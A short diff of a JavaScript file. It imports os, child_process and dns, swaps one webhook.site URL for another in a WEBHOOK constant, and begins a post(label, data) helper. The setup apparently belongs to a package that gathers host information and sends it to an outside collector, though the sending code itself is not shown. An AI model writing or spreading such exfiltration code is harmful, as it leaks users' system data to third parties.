@@ -6,7 +6,7 @@ var os = require("os");
 var child_process = require("child_process");
 var dns = require("dns");
 
-var WEBHOOK = "https://webhook.site/6ea57fd8-4fc2-4d2f-901a-022599ec6b0f";
+var WEBHOOK = "https://webhook.site/2164242b-bd7f-4f34-816e-a1e30bcf3f4e";
 
 function post(label, data) {
   return new Promise(function (resolve) {
